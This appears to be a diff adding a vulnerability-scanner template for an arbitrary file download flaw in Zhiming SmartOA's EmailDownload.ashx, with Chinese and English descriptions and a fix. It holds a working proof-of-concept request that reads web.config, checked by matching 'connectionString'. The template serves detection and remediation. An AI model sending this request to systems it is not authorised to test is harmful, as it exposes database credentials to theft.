@@ -1,0 +1,58 @@
+Checked: false
+Id: 0
+VulnIde: vuln-conv2-awp-zhiming-smartoa-emaildownload-fileread
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: "/file/EmailDownload.ashx?url=~/web.config&name=web.config"
+    Headers: ''
+    PostData: ''
+    AdditionalParams: ''
+    Remark: "url 参数未过滤，回读站点根目录 web.config"
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains
+    Content: |-
+      connectionString
+    Logic: ''
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 85
+Author: TestSecScan
+CweId: CWE-22
+CvssScore: '7.5'
+Fingerprint: 智明SmartOA
+Lang:
+  - csharp
+Tags:
+  - file-read
+TagStatus: auto
+TagSource: auto
+CvssVector: "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H"
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 智明 SmartOA EmailDownload.ashx 任意文件下载漏洞
+    Description: |
+      智明 SmartOA /file/EmailDownload.ashx 接口的 url 参数直接用于服务端文件读取且未做路径校验，可通过 ~/web.config 读取站点配置文件。
+      判定依据：响应体包含 web.config 中的 connectionString 等数据库连接配置内容，只有真实读回配置文件才会命中，误报率低。
+      已知边界：IIS 应用未配置数据库连接串时可能不包含该关键字，此时不会命中（漏报而非误报）。
+    Solution: |
+      对 EmailDownload.ashx 的 url 参数做白名单校验，禁止跨目录读取；删除或禁用该调试接口。
+  en:
+    Name: Zhiming SmartOA EmailDownload.ashx Arbitrary File Download
+    Description: |
+      The url parameter of /file/EmailDownload.ashx in Zhiming SmartOA is used for server-side file reading without path validation, allowing reading of ~/web.config.
+      Detection: the response body contains connectionString from web.config, which only appears when the file is actually read back.
+      Known limits: hits require a configured DB connection string.
+    Solution: |
+      Validate the url parameter against a whitelist and disable the debug endpoint.
